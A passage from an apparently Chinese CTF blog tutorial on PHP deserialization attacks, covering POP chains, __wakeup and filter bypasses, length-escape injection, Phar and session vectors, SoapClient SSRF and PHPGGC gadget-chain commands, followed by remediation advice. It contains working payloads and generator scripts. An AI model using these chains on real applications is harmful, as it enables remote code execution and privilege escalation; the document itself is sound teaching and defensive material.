+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">O:5:&quot;Entry&quot;:1:&#123;s:4:&quot;next&quot;;O:6:&quot;Bridge&quot;:1:&#123;s:6:&quot;runner&quot;;O:6:&quot;Runner&quot;:1:&#123;s:3:&quot;cmd&quot;;s:14:&quot;echo &#x27;POP_OK&#x27;;&quot;;&#125;&#125;&#125;</span><br></pre></td></tr></table></figure>
+<p>把它传给目标的 <code>unserialize()</code> 后，调用过程是：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">Entry::__destruct()</span><br><span class="line">  → Entry::$next 被 echo，触发 Bridge::__toString()</span><br><span class="line">    → Bridge::$runner-&gt;run() 不存在，触发 Runner::__call()</span><br><span class="line">      → eval($this-&gt;cmd)</span><br></pre></td></tr></table></figure>
+<p>注意，这个例子是为了展示调用关系而刻意写成“每个魔术方法直接走到下一个入口”。真实题目通常更隐蔽：可能要在 <code>__wakeup()</code> 里修改引用、利用数组和对象的类型转换，或者借用框架类完成跳板。</p>
+<h3><span id="24-命名空间-私有属性与引用"> 2.4 命名空间、私有属性与引用</span></h3>
+<p><strong>命名空间</strong>：序列化字符串里的类名是完整类名，不带最前面的反斜杠。例如 <code>App\Model\Worker</code> 会以 <code>App\Model\Worker</code> 的形式写入。不要手工估算长度，直接用目标命名空间下的类生成。</p>
+<p><strong>访问私有属性</strong>：如果本地类定义与目标一致，直接构造对象即可。如果只想修改某个私有属性，可使用反射：</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line"><span class="variable">$obj</span> = <span class="keyword">new</span> <span class="title class_">Bridge</span>();</span><br><span class="line"><span class="variable">$ref</span> = <span class="keyword">new</span> <span class="title class_">ReflectionProperty</span>(<span class="title class_">Bridge</span>::<span class="variable language_">class</span>, <span class="string">&#x27;runner&#x27;</span>);</span><br><span class="line"><span class="variable">$ref</span>-&gt;<span class="title function_ invoke__">setAccessible</span>(<span class="literal">true</span>);</span><br><span class="line"><span class="variable">$ref</span>-&gt;<span class="title function_ invoke__">setValue</span>(<span class="variable">$obj</span>, <span class="keyword">new</span> <span class="title class_">Runner</span>());</span><br></pre></td></tr></table></figure>
+<p><strong>引用</strong>：如果目标魔术方法先把属性重置为安全值，可以尝试用 <code>R:</code> 让两个属性共用同一引用；另一处修改后，原本被“保护”的属性也会变化。参考数据可以用 <code>serialize()</code> 生成，再按需理解 <code>R</code> 的指向。</p>
+<h3><span id="25-常见绕过与过滤点"> 2.5 常见绕过与过滤点</span></h3>
+<h4><span id="1-绕过-__wakeup"> 1. 绕过 <code>__wakeup()</code></span></h4>
+<p>CVE-2016-7124（影响 PHP 5.6.25 之前、7.0.10 之前的 7.x 版本）：当序列化字符串里声明的<strong>对象属性数量大于实际属性数量</strong>时，<code>__wakeup()</code> 不会被调用，对象仍可能在销毁阶段触发 <code>__destruct()</code>。</p>
+<p>例如原对象只有一个属性：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">O:4:&quot;Demo&quot;:1:&#123;s:1:&quot;a&quot;;s:3:&quot;bad&quot;;&#125;</span><br></pre></td></tr></table></figure>
+<p>可尝试把对象头改成 <code>O:4:&quot;Demo&quot;:2:&#123;...&#125;</code>。这类 payload 只对受影响版本有效；现代 PHP 通常会直接解析失败或给出警告，不要在所有环境里照搬。</p>
+<h4><span id="2-绕过只匹配序列化开头的过滤"> 2. 绕过只匹配序列化开头的过滤</span></h4>
+<p>如果过滤逻辑只检查字符串是否以 <code>O:</code> 开头，而目标直接接受一个序列化数组，可以把对象放进数组：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">a:1:&#123;i:0;O:4:&quot;Demo&quot;:1:&#123;s:1:&quot;a&quot;;s:3:&quot;bad&quot;;&#125;&#125;</span><br></pre></td></tr></table></figure>
+<p>如果过滤是对整个字符串做正则匹配，这种包装通常无效，需要另找规则漏洞或换用链。</p>
+<h4><span id="3-数字中的加号"> 3. 数字中的加号</span></h4>
+<p>在旧版本中，<code>O:+4:&quot;Demo&quot;</code> 这样的对象长度可以绕过只匹配 <code>O:\d+</code> 的简单正则。该技巧有版本限制：从 PHP 7.2 起，<code>O</code>、<code>s</code> 等类型不再接受加号，不能把它当作通用绕过方式。</p>
+<h4><span id="4-大写-s-类型的十六进制字符串"> 4. 大写 <code>S</code> 类型的十六进制字符串</span></h4>
+<p>PHP 的 <code>S</code> 类型允许用 <code>\xx</code> 十六进制转义字符串中的字节：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">s:4:&quot;\0*\0b&quot;;   →   S:4:&quot;\00*\00b&quot;;</span><br></pre></td></tr></table></figure>
+<p>它可以避开某些直接扫描 NUL 字节或属性名文本的过滤。PHP 8.4 起大写 <code>S</code> 已被弃用，旧版本 CTF 中仍可能遇到。使用时注意长度仍然按解码后的字节数计算，且 <code>S</code> 是否被目标版本的 <code>unserialize()</code> 接受需要实际验证。</p>
+<h4><span id="5-字符串长度逃逸"> 5. 字符串长度逃逸</span></h4>
+<p>“长度逃逸”不是去爆破长度，而是利用了<strong>过滤前后字符串长度不一致</strong>。常见代码模式是：</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line"><span class="variable">$s</span> = <span class="title function_ invoke__">serialize</span>(<span class="variable">$obj</span>);</span><br><span class="line"><span class="variable">$s</span> = <span class="title function_ invoke__">str_replace</span>(<span class="string">&#x27;x&#x27;</span>, <span class="string">&#x27;yy&#x27;</span>, <span class="variable">$s</span>);  <span class="comment">// 过滤后变长</span></span><br><span class="line"><span class="variable">$obj</span> = <span class="title function_ invoke__">unserialize</span>(<span class="variable">$s</span>);</span><br></pre></td></tr></table></figure>
+<p>PHP 反序列化时先看声明长度，再按长度读取内容；内容被替换变长后，多出来的字符会被当成后续的序列化结构。</p>
+<p>下面是一个可以本地运行的简化例子：</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br></pre></td><td class="code"><pre><span class="line"><span class="class"><span class="keyword">class</span> <span class="title">User</span> </span>&#123;</span><br><span class="line">    <span class="keyword">public</span> <span class="variable">$name</span>;</span><br><span class="line">    <span class="keyword">public</span> <span class="variable">$isAdmin</span> = <span class="literal">false</span>;</span><br><span class="line">&#125;</span><br><span class="line"></span><br><span class="line"><span class="function"><span class="keyword">function</span> <span class="title">filter</span>(<span class="params"><span class="variable">$s</span></span>) </span>&#123;</span><br><span class="line">    <span class="keyword">return</span> <span class="title function_ invoke__">str_replace</span>(<span class="string">&#x27;x&#x27;</span>, <span class="string">&#x27;yy&#x27;</span>, <span class="variable">$s</span>);   <span class="comment">// 一个 x 变成一个 yy，净增 1 个字符</span></span><br><span class="line">&#125;</span><br><span class="line"></span><br><span class="line"><span class="variable">$inject</span> = <span class="string">&#x27;&quot;;s:7:&quot;isAdmin&quot;;b:1;&#125;&#x27;</span>;</span><br><span class="line"><span class="variable">$input</span> = <span class="title function_ invoke__">str_repeat</span>(<span class="string">&#x27;x&#x27;</span>, <span class="title function_ invoke__">strlen</span>(<span class="variable">$inject</span>)) . <span class="variable">$inject</span>;</span><br><span class="line"></span><br><span class="line"><span class="variable">$u</span> = <span class="keyword">new</span> <span class="title class_">User</span>();</span><br><span class="line"><span class="variable">$u</span>-&gt;name = <span class="variable">$input</span>;</span><br><span class="line"><span class="variable">$s</span> = <span class="title function_ invoke__">filter</span>(<span class="title function_ invoke__">serialize</span>(<span class="variable">$u</span>));</span><br><span class="line"></span><br><span class="line"><span class="title function_ invoke__">var_dump</span>(<span class="title function_ invoke__">unserialize</span>(<span class="variable">$s</span>));</span><br></pre></td></tr></table></figure>
+<p>这里注入串的长度是 21。输入中放了 21 个 <code>x</code>，过滤后变成 42 个 <code>y</code>；而序列化时已经声明 name 长度为 42，因此解析器读完这 42 个 <code>y</code> 后，正好开始解析注入的 <code>&quot;;s:7:&quot;isAdmin&quot;;b:1;&#125;</code>。原本后面的 <code>isAdmin=false</code> 变成了尾部多余数据，PHP 8.3+ 可能提示 <code>Extra data</code> 警告，但对象已经生成。</p>
+<p>如果替换让字符串<strong>变短</strong>，解析器为了凑够声明长度，会继续“吞掉”后面的序列化结构；这时需要构造填充并精确计算被吞掉的字节数，让注入内容替代原来的字段。两种方向的共同点都是：</p>
+<ul>
+<li>过滤发生在 <code>serialize()</code> 之后、<code>unserialize()</code> 之前；</li>
+<li>替换前后长度不同；</li>
+<li>攻击者能控制被替换的字符，并能安排后续结构。</li>
+</ul>
+<p>实际做题时一般先写本地脚本固定对象结构，再计算长度差，不要只凭感觉手改。</p>
+<h2><span id="三-phar-反序列化"> 三、Phar 反序列化</span></h2>
+<h3><span id="31-原理"> 3.1 原理</span></h3>
+<p>Phar（PHP Archive）是 PHP 的归档格式，归档可以携带 metadata。<strong>在 PHP 8.0 之前</strong>，通过 <code>phar://</code> 流包装器访问归档中的文件时，metadata 会被自动反序列化，从而可能触发 <code>__wakeup()</code>、<code>__destruct()</code> 等魔术方法。</p>
+<p>从 PHP 8.0 开始，普通文件操作不再自动反序列化 metadata；只有显式调用 <code>Phar::getMetadata()</code> 等接口时才可能触发。因此看到“Phar 反序列化”题目时，先确认目标 PHP 版本和触发写法，不能默认 PHP 8 也能用旧 payload。</p>
+<p>影响这个利用链的条件包括：</p>
+<ul>
+<li>目标启用了 phar 扩展（通常是默认启用）；</li>
+<li>攻击者可控制传给文件函数的路径，并能让路径以 <code>phar://</code> 开头；</li>
+<li>目标能读取到上传的 Phar 文件；</li>
+<li>目标环境中存在匹配的类定义；</li>
+<li>触发版本/接口满足上述条件。</li>
+</ul>
+<h3><span id="32-生成-phar-文件"> 3.2 生成 Phar 文件</span></h3>
+<p>本地生成时需要允许写 Phar，通常要使用 <code>-d phar.readonly=0</code>：</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br></pre></td><td class="code"><pre><span class="line"><span class="meta">&lt;?php</span></span><br><span class="line"><span class="comment">// 保存为 make_phar.php，用 php -d phar.readonly=0 make_phar.php 执行</span></span><br><span class="line"><span class="class"><span class="keyword">class</span> <span class="title">Probe</span> </span>&#123;</span><br><span class="line">    <span class="keyword">public</span> <span class="variable">$cmd</span>;</span><br><span class="line"></span><br><span class="line">    <span class="keyword">public</span> <span class="function"><span class="keyword">function</span> <span class="title">__wakeup</span>(<span class="params"></span>) </span>&#123;</span><br><span class="line">        <span class="title function_ invoke__">file_put_contents</span>(<span class="string">&#x27;/tmp/ctf_phar_hit.txt&#x27;</span>, <span class="string">&#x27;triggered: &#x27;</span> . <span class="variable">$this</span>-&gt;cmd);</span><br><span class="line">    &#125;</span><br><span class="line">&#125;</span><br><span class="line"></span><br><span class="line">@<span class="title function_ invoke__">unlink</span>(<span class="string">&#x27;/tmp/ctf_probe.phar&#x27;</span>);</span><br><span class="line"><span class="variable">$phar</span> = <span class="keyword">new</span> <span class="title class_">Phar</span>(<span class="string">&#x27;/tmp/ctf_probe.phar&#x27;</span>);</span><br><span class="line"><span class="variable">$phar</span>-&gt;<span class="title function_ invoke__">startBuffering</span>();</span><br><span class="line"><span class="variable">$phar</span>-&gt;<span class="title function_ invoke__">addFromString</span>(<span class="string">&#x27;test.txt&#x27;</span>, <span class="string">&#x27;hello&#x27;</span>);</span><br><span class="line"><span class="variable">$phar</span>-&gt;<span class="title function_ invoke__">setStub</span>(<span class="string">&quot;&lt;?php __HALT_COMPILER(); ?&gt;&quot;</span>);</span><br><span class="line"><span class="variable">$phar</span>-&gt;<span class="title function_ invoke__">setMetadata</span>(<span class="keyword">new</span> <span class="title class_">Probe</span>());</span><br><span class="line"><span class="variable">$phar</span>-&gt;<span class="title function_ invoke__">stopBuffering</span>();</span><br></pre></td></tr></table></figure>
+<p>在 PHP 8.0 之前的版本中，普通的文件操作就能触发 metadata 反序列化：</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="title function_ invoke__">file_exists</span>(<span class="string">&#x27;phar:///tmp/ctf_probe.phar/test.txt&#x27;</span>);</span><br></pre></td></tr></table></figure>
+<h3><span id="33-ctf-中的利用要点"> 3.3 CTF 中的利用要点</span></h3>
+<ul>
+<li>生成器和目标必须使用<strong>同一套类名与属性名</strong>，否则目标可能得到 <code>__PHP_Incomplete_Class</code>，或者触发不到预期的魔术方法。</li>
+<li>归档文件的扩展名不一定必须是 <code>.phar</code>。常见做法是把它伪装成图片、压缩包或普通上传文件，再让目标文件函数接收 <code>phar://</code> 路径。</li>
+<li>目标上真正执行的是“文件函数解析 <code>phar://</code> 路径”这件事，而不是直接调用 <code>unserialize()</code>。</li>
+<li>在 PHP 8.0+，需要目标显式调用 <code>getMetadata()</code> 之类的接口；直接 <code>file_exists('phar://...')</code> 不再自动触发。</li>
+<li><code>phar.readonly=0</code> 只需要在攻击者自己的生成环境或题目允许的环境里设置，不是目标服务器必须满足的条件。</li>
+</ul>
+<p>相关防护和更安全的 metadata 读取选项见第七节。</p>
+<h2><span id="四-session-反序列化"> 四、Session 反序列化</span></h2>
+<h3><span id="41-session-的三种常见序列化格式"> 4.1 Session 的三种常见序列化格式</span></h3>
+<p>PHP Session 的存储格式依赖 <code>session.serialize_handler</code>，常见取值如下：</p>
+<table>
+<thead>
+<tr>
+<th>handler</th>
+<th>存储示例</th>
+<th>特点</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>php</code></td>
+<td><code>user|s:5:&quot;admin&quot;;</code></td>
+<td><code>键|serialize(值)</code>，默认值</td>
+</tr>
+<tr>
+<td><code>php_serialize</code></td>
+<td><code>a:1:&#123;s:4:&quot;user&quot;;s:5:&quot;admin&quot;;&#125;</code></td>
+<td>直接对整个 <code>$_SESSION</code> 数组做 <code>serialize()</code></td>
+</tr>
+<tr>
+<td><code>php_binary</code></td>
+<td><code>\x04user</code> + <code>s:5:&quot;admin&quot;;</code></td>
+<td>键名长度前缀 + 键名 + 序列化值</td>
+</tr>
+</tbody>
+</table>
+<p><code>session_start()</code> 会按当前 handler 读取并还原 session 数据。利用点通常出现在以下情况：</p>
+<ul>
+<li>写入端和读取端使用不同的 handler；</li>
+<li>用户可影响 session 的键名或反序列化数据；</li>
+<li>session 文件可被本地文件包含读取，或 session 存储本身可被写入；</li>
+<li>上传进度等功能把用户输入写入了 Session。</li>
+</ul>
+<h3><span id="42-handler-不一致"> 4.2 Handler 不一致</span></h3>
+<p>一个典型思路是：写入端用 <code>php_serialize</code> 存储整个数组，读取端却用 <code>php</code> 解析，后者会寻找 <code>|</code> 作为键和值的分隔符，并把 <code>|</code> 后面的内容交给 <code>unserialize()</code>。</p>
+<p>当 <code>session.upload_progress.enabled=On</code> 时，上传表单中的进度字段会进入 Session。相关键值大致是：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">session.upload_progress.prefix . $_POST[session.upload_progress.name]</span><br></pre></td></tr></table></figure>
+<p>这个键名包含用户可控内容。如果能在其中放入 <code>|</code> 和序列化对象片段，而另一处代码又用不一致的 handler 读取同一个 session，就可能把攻击者提供的字符串送进 <code>unserialize()</code>。常见条件还包括：</p>
+<ul>
+<li>写入端和读取端共享同一个 session 存储；</li>
+<li>知道或能控制 session ID；</li>
+<li>上传进度信息在读取时仍然存在，例如利用竞态窗口，或在题目环境中 <code>cleanup</code> 被关闭；</li>
+<li>目标存在可用的类与 POP 链。</li>
+</ul>
+<p>另一个经常与 Session 一起出现、但严格说不属于“对象反序列化”的问题是：上传进度会把用户可控的文件名、字段名写入 session 文件。如果应用存在本地文件包含，且 session 文件能被包含，攻击者可能在 session 文件中注入 PHP 代码。这和 handler 不一致导致的对象注入应分开判断。</p>
+<h3><span id="43-排查方法"> 4.3 排查方法</span></h3>
+<ol>
+<li>查看 <code>session.serialize_handler</code> 的全局值，以及各脚本是否用 <code>ini_set()</code> 修改过。</li>
+<li>查看 <code>session.upload_progress.enabled</code>、<code>session.upload_progress.cleanup</code>、<code>session.save_path</code>。</li>
+<li>查找所有 <code>session_start()</code>、<code>session_id()</code> 和文件包含点。</li>
+<li>确认 Session 存储目录权限，以及攻击者是否能预置或读取 session 文件。</li>
+<li>检查类定义和自动加载是否在 <code>session_start()</code> 之前完成。</li>
+</ol>
+<h2><span id="五-原生类与框架组件链"> 五、原生类与框架组件链</span></h2>
+<h3><span id="51-soapclientssrf-与请求头控制"> 5.1 SoapClient：SSRF 与请求头控制</span></h3>
+<p><code>SoapClient</code> 有一个有意思的特性：对不存在的 SOAP 方法调用会走 <code>__call()</code>，进而向 <code>location</code> 指定的地址发送 HTTP 请求。因此它可以成为 POP 链的终点，构造 SSRF。</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br></pre></td><td class="code"><pre><span class="line"><span class="class"><span class="keyword">class</span> <span class="title">SoapCaller</span> </span>&#123;</span><br><span class="line">    <span class="keyword">public</span> <span class="variable">$client</span>;</span><br><span class="line"></span><br><span class="line">    <span class="keyword">public</span> <span class="function"><span class="keyword">function</span> <span class="title">__destruct</span>(<span class="params"></span>) </span>&#123;</span><br><span class="line">        <span class="variable language_">$this</span>-&gt;client-&gt;<span class="title function_ invoke__">ping</span>();   <span class="comment">// SoapClient 没有 ping 方法，触发 __call()</span></span><br><span class="line">    &#125;</span><br><span class="line">&#125;</span><br><span class="line"></span><br><span class="line"><span class="variable">$client</span> = <span class="keyword">new</span> <span class="title class_">SoapClient</span>(<span class="literal">null</span>, [</span><br><span class="line">    <span class="string">&#x27;location&#x27;</span> =&gt; <span class="string">&#x27;http://127.0.0.1:8080/&#x27;</span>,</span><br><span class="line">    <span class="string">&#x27;uri&#x27;</span>      =&gt; <span class="string">&#x27;http://127.0.0.1:8080/&#x27;</span>,</span><br><span class="line">    <span class="string">&#x27;user_agent&#x27;</span> =&gt; <span class="string">&#x27;ctf-demo&#x27;</span>,</span><br><span class="line">]);</span><br><span class="line"></span><br><span class="line"><span class="variable">$p</span> = <span class="keyword">new</span> <span class="title class_">SoapCaller</span>();</span><br><span class="line"><span class="variable">$p</span>-&gt;client = <span class="variable">$client</span>;</span><br><span class="line"></span><br><span class="line"><span class="keyword">echo</span> <span class="title function_ invoke__">serialize</span>(<span class="variable">$p</span>);</span><br></pre></td></tr></table></figure>
+<p>前提是目标启用了 SOAP 扩展，并且目标地址允许被请求。CTF 中常见目标会禁止直接访问内网，但服务器自身可以访问 <code>127.0.0.1</code>，这类 SSRF 就可能继续访问内部接口。</p>
+<p>在允许的 PHP 版本和配置下，<code>user_agent</code> 等选项还可能包含 CRLF，从而影响 HTTP 请求头。不同版本对换行字符的处理不同，实际利用前要确认版本行为。</p>
+<p>构造 <code>SoapClient</code> 时也可以把序列化结果中的敏感字段替换，或者利用 <code>__call()</code> 传递的参数控制请求体。它不是一个“反序列化后自动发请求”的类，真正发请求的是后续被触发的 <code>__call()</code>。</p>
+<h3><span id="52-框架与组件链"> 5.2 框架与组件链</span></h3>
+<p>现代 PHP 应用大量使用 Composer 依赖。CTF 里经常不需要自己写链，直接利用目标引入的框架或库即可。以下命令和类名来自 PHPGGC，具体支持范围以工具的 <code>-i</code> 输出为准：</p>
+<table>
+<thead>
+<tr>
+<th>目标</th>
+<th>示例链编号</th>
+<th>常见终点</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>ThinkPHP 5.1.x–5.2.x</td>
+<td><code>ThinkPHP/RCE1</code></td>
+<td>函数调用型 RCE，<code>__destruct</code></td>
+</tr>
+<tr>
+<td>ThinkPHP 5.0.24</td>
+<td><code>ThinkPHP/RCE2</code></td>
+<td>函数调用型 RCE，<code>__destruct</code></td>
+</tr>
+<tr>
+<td>Laravel 5.4.0–9.1.8+</td>
+<td><code>Laravel/RCE9</code></td>
+<td>函数调用型 RCE，<code>__destruct</code></td>
+</tr>
+<tr>
+<td>Yii2 &lt; 2.0.38</td>
+<td><code>Yii2/RCE1</code></td>
+<td>函数调用型 RCE，<code>__destruct</code></td>
+</tr>
+<tr>
+<td>Monolog</td>
+<td><code>Monolog/RCE1</code></td>
+<td>函数调用型 RCE，<code>__destruct</code></td>
+</tr>
+<tr>
+<td>Guzzle 4.0.0-rc2–7.5.0+</td>
+<td><code>Guzzle/FW1</code></td>
+<td>任意文件写入，<code>__destruct</code></td>
+</tr>
+</tbody>
+</table>
+<p>这类链的共同特点是：需要目标实际安装对应版本、类能够自动加载，而且魔术方法在目标脚本的调用路径中会被触发。CTF 中如果源码给出了 <code>vendor</code> 目录或 <code>composer.json</code>，先确认版本和可用类。</p>
+<p>另外，不能因为某个内置类（例如某些 SPL 迭代器）有 <code>__toString()</code> 就认为它一定能直接放进 payload：部分内部类禁止 <code>serialize()</code>，有些类需要特定构造参数。应以目标 PHP 版本和源码为准。</p>
+<h2><span id="六-工具与做题流程"> 六、工具与做题流程</span></h2>
+<h3><span id="61-phpggc"> 6.1 PHPGGC</span></h3>
+<p>PHPGGC 收录了大量现成的 PHP gadget chains，可以列出、查看和生成 payload：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line">./phpggc -l</span><br><span class="line">./phpggc -l laravel</span><br><span class="line">./phpggc -i Laravel/RCE9</span><br><span class="line">./phpggc Laravel/RCE9 system <span class="built_in">id</span></span><br><span class="line">./phpggc -b Laravel/RCE9 system <span class="built_in">id</span></span><br><span class="line">./phpggc -u Laravel/RCE9 system <span class="built_in">id</span></span><br></pre></td></tr></table></figure>
+<p>生成 Phar 时，可结合本地 Phar 写入权限：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">php -d phar.readonly=0 ./phpggc -p phar -o /tmp/probe.phar Monolog/RCE1 system <span class="built_in">id</span></span><br></pre></td></tr></table></figure>
+<p>常用选项：</p>
+<ul>
+<li><code>-l</code>：列出链；后面可以跟框架名过滤。</li>
+<li><code>-i</code>：查看某条链的版本范围、类型、入口魔术方法和参数格式。</li>
+<li><code>-b</code>：输出 Base64。</li>
+<li><code>-u</code>：输出 URL 编码。</li>
+<li><code>-p phar</code>：生成 Phar 文件。</li>
+<li><code>-f</code>：fast destruct，调整对象析构时机。</li>
+<li><code>-a</code>：使用 <code>S</code> 十六进制字符串形式，适合绕过某些 NUL 字节过滤，但不是所有版本都支持。</li>
+</ul>
+<p>不要在不信任的 payload 上直接使用会执行本地测试的选项，生成和验证应放在隔离虚拟机或 CTF 容器里。</p>
+<h3><span id="62-一般做题流程"> 6.2 一般做题流程</span></h3>
+<ol>
+<li><strong>确认入口</strong>：找到直接或间接触发反序列化的参数、Cookie、缓存或文件操作。</li>
+<li><strong>确认版本与扩展</strong>：PHP 版本决定 <code>__wakeup()</code> 绕过、Phar 触发和 <code>S</code> 格式是否可用。</li>
+<li><strong>读源码找类</strong>：先看业务类，再看框架依赖；重点搜索所有魔术方法和危险函数。</li>
+<li><strong>判断链的触发点</strong>：是 <code>unserialize()</code> 当下触发，还是脚本结束、字符串转换、方法调用时触发。</li>
+<li><strong>在本地生成对象图</strong>：用相同类名、属性名和命名空间，直接 <code>serialize()</code>，不要手算长度。</li>
+<li><strong>通过入口的过滤</strong>：处理 URL 编码、Base64、正则、长度、<code>allowed_classes</code> 等限制。</li>
+<li><strong>构造触发环境</strong>：必要时使用 Phar、Session 或 SoapClient 入口。</li>
+<li><strong>验证与记录</strong>：记录版本、payload、触发条件和调用链，方便复现与修复。</li>
+</ol>
+<h2><span id="七-修复与防御"> 七、修复与防御</span></h2>
+<h3><span id="71-根本原则"> 7.1 根本原则</span></h3>
+<p><strong>不要把不可信输入传给 <code>unserialize()</code>。</strong> PHP 官方文档也明确提醒，即使传入 <code>allowed_classes</code> 选项，也不应把用户输入直接反序列化。需要传递结构化数据时，优先使用 JSON：</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="variable">$data</span> = <span class="title function_ invoke__">json_decode</span>(<span class="variable">$input</span>, <span class="literal">true</span>, <span class="number">512</span>, JSON_THROW_ON_ERROR);</span><br></pre></td></tr></table></figure>
+<p>如果必须反序列化外部数据，至少应考虑：</p>
+<ul>
+<li>使用 JSON 等不实例化任意对象的数据格式；</li>
+<li>对数据做完整性校验，例如 HMAC 签名，且密钥不泄露；</li>
+<li>只有在数据来源可信、格式固定且经过严格校验时才反序列化；</li>
+<li>用 <code>allowed_classes</code> 限制可实例化的类，例如 <code>['allowed_classes' =&gt; false]</code>，或只允许明确需要的类；</li>
+<li>对反序列化后的类型和字段做白名单校验，不要直接信任对象属性。</li>
+</ul>
+<p><code>allowed_classes</code> 不是万能修复：它只能减少可加载的类，应用仍可能因魔术方法、类型混淆或不完整对象产生问题。</p>
+<h3><span id="72-代码与配置层面"> 7.2 代码与配置层面</span></h3>
+<ul>
+<li>升级 PHP、框架和 Composer 依赖，避免使用含已知 gadget chain 的旧版本。</li>
+<li>避免让魔术方法对可控属性执行危险操作；不要让 <code>__destruct()</code>、<code>__wakeup()</code> 等直接调用 <code>eval()</code>、<code>system()</code>、<code>include()</code> 或执行未校验的文件操作。</li>
+<li>对真正的业务对象使用明确的类型检查，避免把用户提供的类名、属性数量或对象类型直接用于敏感逻辑。</li>
+<li>生产环境保持 <code>phar.readonly=1</code>；如果不需要 Phar 流包装器，可以禁用或限制其使用；不要对不可信 Phar 调用 <code>getMetadata()</code>，需要时用 <code>allowed_classes</code> 限制反序列化。</li>
+<li>Session 方面，统一各应用的 <code>session.serialize_handler</code>，共享存储时尤其要注意；不使用上传进度时关闭 <code>session.upload_progress.enabled</code>，保持 <code>cleanup</code> 开启；限制 session 文件权限，避免本地文件包含。</li>
+<li>为应用配置最小权限，减少危险函数、数据库和文件权限带来的影响；WAF 只能作为纵深防御，不能替代修复。</li>
+<li>对异常、警告和序列化失败做安全处理，避免详细信息暴露路径、类名和版本。</li>
+</ul>
+<h2><span id="八-参考资料"> 八、参考资料</span></h2>
+<ul>
+<li><a target="_blank" rel="noopener" href="https://www.php.net/manual/en/function.serialize.php">PHP Manual: serialize</a></li>
+<li><a target="_blank" rel="noopener" href="https://www.php.net/manual/en/function.unserialize.php">PHP Manual: unserialize</a></li>
+<li><a target="_blank" rel="noopener" href="https://www.php.net/manual/en/language.oop5.magic.php">PHP Manual: Magic Methods</a></li>
+<li><a target="_blank" rel="noopener" href="https://www.php.net/manual/en/class.phar.php">PHP Manual: Phar</a></li>
+<li><a target="_blank" rel="noopener" href="https://www.php.net/manual/en/session.configuration.php">PHP Manual: Session Runtime Configuration</a></li>
+<li><a target="_blank" rel="noopener" href="https://www.php.net/manual/en/session.upload-progress.php">PHP Manual: Session Upload Progress</a></li>
+<li><a target="_blank" rel="noopener" href="https://bugs.php.net/bug.php?id=72663">PHP Bug #72663 (CVE-2016-7124)</a></li>
+<li><a target="_blank" rel="noopener" href="https://github.com/ambionics/phpggc">PHPGGC</a></li>
+<li><a target="_blank" rel="noopener" href="https://cheatsheetseries.owasp.org/cheatsheets/Deserialization_Cheat_Sheet.html">OWASP Deserialization Cheat Sheet</a></li>
+</ul>
+</article><div class="post-copyright"><div class="post-copyright__author"><span class="post-copyright-meta"><i class="fas fa-circle-user fa-fw"></i>文章作者: </span><span class="post-copyright-info"><a href="http://Astronomia001.github.io">Astronomia001</a></span></div><div class="post-copyright__type"><span class="post-copyright-meta"><i class="fas fa-square-arrow-up-right fa-fw"></i>文章链接: </span><span class="post-copyright-info"><a href="http://astronomia001.github.io/2024/06/30/PHP%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96/">http://astronomia001.github.io/2024/06/30/PHP%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96/</a></span></div><div class="post-copyright__notice"><span class="post-copyright-meta"><i class="fas fa-circle-exclamation fa-fw"></i>版权声明: </span><span class="post-copyright-info">本博客所有文章除特别声明外，均采用 <a href="https://creativecommons.org/licenses/by-nc-sa/4.0/" target="_blank">CC BY-NC-SA 4.0</a> 许可协议。转载请注明来源 <a 